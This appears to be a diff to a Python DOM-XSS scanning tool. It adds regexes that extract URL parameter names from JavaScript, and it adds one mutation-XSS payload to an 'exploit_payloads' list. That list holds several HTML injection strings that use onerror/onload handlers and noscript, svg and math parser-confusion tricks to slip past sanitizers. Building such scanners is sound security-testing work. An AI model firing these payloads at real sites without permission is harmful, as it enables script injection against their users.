@@ -33,6 +33,9 @@ PARAM_NAME_RES = (
     re.compile(r"""\[(?:\?&|&\?|\\?\?&|&\\?\?)\]\(?([A-Za-z0-9_.\-]{1,40})="""),
     re.compile(r"""["'`][?&#]([A-Za-z0-9_.\-]{1,40})=["'`]"""),
     re.compile(r"""(?:split|indexOf|includes|startsWith)\(\s*["'`][?&#]?([A-Za-z0-9_.\-]{1,40})=["'`]"""),
+    re.compile(r"""\[\s*["'`]([A-Za-z_][A-Za-z0-9_.\-]{1,39})["'`]\s*,[^\]\n]{0,80}\]\s*\.\s*join\(\s*["'`]=["'`]\s*\)"""),
+    re.compile(r"""["'`][?&]["'`]\s*\+\s*["'`]([A-Za-z_][A-Za-z0-9_.\-]{1,39})=?["'`]"""),
+    re.compile(r"""\.(?:set|append)\(\s*["'`]([A-Za-z_][A-Za-z0-9_.\-]{1,39})["'`]\s*,"""),
     re.compile(r"""\$route\.query\.([A-Za-z0-9_]{1,40})"""),
     re.compile(r"""\bquery(?:Params)?\[\s*["'`]([A-Za-z0-9_.\-]{1,40})["'`]\s*\]"""),
 )
@@ -1355,6 +1358,7 @@ def exploit_payloads(sink, snippet, canary, m):
         return out
     out = ["<img src=x onerror=%s>" % a, "<svg onload=%s>" % a,
            "<noscript><p title=\"</noscript><img src=x onerror=%s>\">" % a,
+           "x<noscript><!--</noscript><img src=x onerror=%s>--></noscript>" % a,
            "<svg></p><title><a id=\"</title><img src=x onerror=%s>\">" % a,
            "<form><math><mtext></form><img src=x onerror=%s>" % a]
     i = (snippet or "").find(canary)
